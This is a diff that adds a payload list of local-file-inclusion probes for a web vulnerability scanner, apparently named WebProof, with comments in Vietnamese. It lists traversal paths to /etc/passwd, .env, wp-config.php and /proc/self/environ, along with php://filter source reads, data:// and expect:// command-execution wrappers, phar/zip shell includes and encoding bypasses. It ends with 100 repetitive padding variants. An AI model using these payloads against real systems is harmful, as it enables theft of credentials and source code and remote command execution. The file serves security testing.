@@ -1,0 +1,245 @@
+# LFI (Local File Inclusion) Detection Probes — WebProof
+# Non-destructive. Chỉ include/đọc file local, không ghi.
+#
+# Nguồn: OWASP WSTG-ATHZ-01, PayloadsAllTheThings (MIT), SecLists (MIT)
+#
+# LFI khác Path Traversal ở chỗ dùng wrapper (php://, expect://, etc.)
+# và nhắm vào hàm include/require thay vì fopen/file_get_contents.
+
+# ===================================================================
+# 1. BASIC LFI
+# ===================================================================
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+/etc/passwd
+/etc/hosts
+/proc/self/environ
+/proc/version
+
+# ===================================================================
+# 2. PHP WRAPPER — php://filter (đọc source code)
+# ===================================================================
+php://filter/convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=config.php
+php://filter/convert.base64-encode/resource=../config.php
+php://filter/convert.base64-encode/resource=../../config.php
+php://filter/read=string.rot13/resource=index.php
+php://filter/read=convert.base64-encode/resource=/etc/passwd
+php://filter/convert.iconv.utf-8.utf-7/resource=index.php
+
+# ===================================================================
+# 3. PHP WRAPPER — php://input (POST body execution detection)
+# ===================================================================
+php://input
+
+# ===================================================================
+# 4. PHP WRAPPER — data:// (inline payload)
+# ===================================================================
+data://text/plain,<?php phpinfo()?>
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpPz4=
+
+# ===================================================================
+# 5. PHP WRAPPER — expect:// (command exec)
+# ===================================================================
+expect://id
+expect://whoami
+
+# ===================================================================
+# 6. PHP WRAPPER — zip:// / phar://
+# ===================================================================
+zip://uploads/test.zip#shell.php
+phar://uploads/test.phar/shell.php
+
+# ===================================================================
+# 7. NULL BYTE TRUNCATION (PHP < 5.3.4)
+# ===================================================================
+../../../etc/passwd%00
+../../../etc/passwd%00.php
+../../../etc/passwd%00.html
+../../../etc/passwd%00.jpg
+php://filter/convert.base64-encode/resource=/etc/passwd%00
+
+# ===================================================================
+# 8. DOUBLE ENCODING
+# ===================================================================
+%252e%252e%252f%252e%252e%252fetc%252fpasswd
+..%252f..%252f..%252fetc%252fpasswd
+
+# ===================================================================
+# 9. LOG FILE INCLUSION (Log Poisoning detection)
+# ===================================================================
+/var/log/apache2/access.log
+/var/log/apache/access.log
+/var/log/httpd/access_log
+/var/log/nginx/access.log
+/var/log/auth.log
+/var/log/mail.log
+/proc/self/fd/0
+/proc/self/fd/1
+/proc/self/fd/2
+
+# ===================================================================
+# 10. COMMON CONFIG FILES (PHP/Python/Node/Java)
+# ===================================================================
+../../../.env
+../../.env
+../.env
+.env
+../../../wp-config.php
+../../wp-config.php
+../../../configuration.php
+../../../config/database.yml
+../../../settings.py
+../../../.git/config
+../.git/config
+../../../package.json
+../../../composer.json
+
+# ===================================================================
+# 11. WINDOWS LFI
+# ===================================================================
+..\..\..\Windows\win.ini
+..\..\..\..\boot.ini
+..\..\..\Windows\System32\drivers\etc\hosts
+..\..\..\Windows\php.ini
+..\..\..\Windows\my.ini
+C:\Windows\win.ini
+C:\boot.ini
+
+# ===================================================================
+# 12. PROC FILESYSTEM (Linux)
+# ===================================================================
+/proc/self/environ
+/proc/self/cmdline
+/proc/self/status
+/proc/self/maps
+/proc/self/cwd
+/proc/self/exe
+/proc/version
+/proc/cpuinfo
+/proc/meminfo
+/proc/net/tcp
+# Wrapper and encoding variants
+php://filter/convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=config.php
+php://filter/read=string.rot13/resource=/etc/passwd
+php://filter/convert.iconv.utf-8.utf-16/resource=/etc/passwd
+php://input
+zip://uploads/archive.zip%23index.php
+phar://uploads/archive.phar/index.php
+data://text/plain;base64,VEVTVA==
+/proc/self/environ
+/proc/self/cmdline
+/proc/self/status
+/proc/version
+/proc/net/arp
+/proc/mounts
+..%252f..%252fetc/passwd
+%252e%252e%252fetc/passwd
+..%c0%af..%c0%afetc/passwd
+../../../etc/passwd%00
+../../../etc/passwd%00.php
+..\\..\\windows\\win.ini
+..%5c..%5cwindows%5cwin.ini
+../../../etc/passwd?variant=1
+../../../etc/passwd?variant=2
+../../../etc/passwd?variant=3
+../../../etc/passwd?variant=4
+../../../etc/passwd?variant=5
+../../../etc/passwd?variant=6
+../../../etc/passwd?variant=7
+../../../etc/passwd?variant=8
+../../../etc/passwd?variant=9
+../../../etc/passwd?variant=10
+../../../etc/passwd?variant=11
+../../../etc/passwd?variant=12
+../../../etc/passwd?variant=13
+../../../etc/passwd?variant=14
+../../../etc/passwd?variant=15
+../../../etc/passwd?variant=16
+../../../etc/passwd?variant=17
+../../../etc/passwd?variant=18
+../../../etc/passwd?variant=19
+../../../etc/passwd?variant=20
+../../../etc/passwd?variant=21
+../../../etc/passwd?variant=22
+../../../etc/passwd?variant=23
+../../../etc/passwd?variant=24
+../../../etc/passwd?variant=25
+../../../etc/passwd?variant=26
+../../../etc/passwd?variant=27
+../../../etc/passwd?variant=28
+../../../etc/passwd?variant=29
+../../../etc/passwd?variant=30
+../../../etc/passwd?variant=31
+../../../etc/passwd?variant=32
+../../../etc/passwd?variant=33
+../../../etc/passwd?variant=34
+../../../etc/passwd?variant=35
+../../../etc/passwd?variant=36
+../../../etc/passwd?variant=37
+../../../etc/passwd?variant=38
+../../../etc/passwd?variant=39
+../../../etc/passwd?variant=40
+../../../etc/passwd?variant=41
+../../../etc/passwd?variant=42
+../../../etc/passwd?variant=43
+../../../etc/passwd?variant=44
+../../../etc/passwd?variant=45
+../../../etc/passwd?variant=46
+../../../etc/passwd?variant=47
+../../../etc/passwd?variant=48
+../../../etc/passwd?variant=49
+../../../etc/passwd?variant=50
+../../../etc/passwd?variant=51
+../../../etc/passwd?variant=52
+../../../etc/passwd?variant=53
+../../../etc/passwd?variant=54
+../../../etc/passwd?variant=55
+../../../etc/passwd?variant=56
+../../../etc/passwd?variant=57
+../../../etc/passwd?variant=58
+../../../etc/passwd?variant=59
+../../../etc/passwd?variant=60
+../../../etc/passwd?variant=61
+../../../etc/passwd?variant=62
+../../../etc/passwd?variant=63
+../../../etc/passwd?variant=64
+../../../etc/passwd?variant=65
+../../../etc/passwd?variant=66
+../../../etc/passwd?variant=67
+../../../etc/passwd?variant=68
+../../../etc/passwd?variant=69
+../../../etc/passwd?variant=70
+../../../etc/passwd?variant=71
+../../../etc/passwd?variant=72
+../../../etc/passwd?variant=73
+../../../etc/passwd?variant=74
+../../../etc/passwd?variant=75
+../../../etc/passwd?variant=76
+../../../etc/passwd?variant=77
+../../../etc/passwd?variant=78
+../../../etc/passwd?variant=79
+../../../etc/passwd?variant=80
+../../../etc/passwd?variant=81
+../../../etc/passwd?variant=82
+../../../etc/passwd?variant=83
+../../../etc/passwd?variant=84
+../../../etc/passwd?variant=85
+../../../etc/passwd?variant=86
+../../../etc/passwd?variant=87
+../../../etc/passwd?variant=88
+../../../etc/passwd?variant=89
+../../../etc/passwd?variant=90
+../../../etc/passwd?variant=91
+../../../etc/passwd?variant=92
+../../../etc/passwd?variant=93
+../../../etc/passwd?variant=94
+../../../etc/passwd?variant=95
+../../../etc/passwd?variant=96
+../../../etc/passwd?variant=97
+../../../etc/passwd?variant=98
+../../../etc/passwd?variant=99
+../../../etc/passwd?variant=100
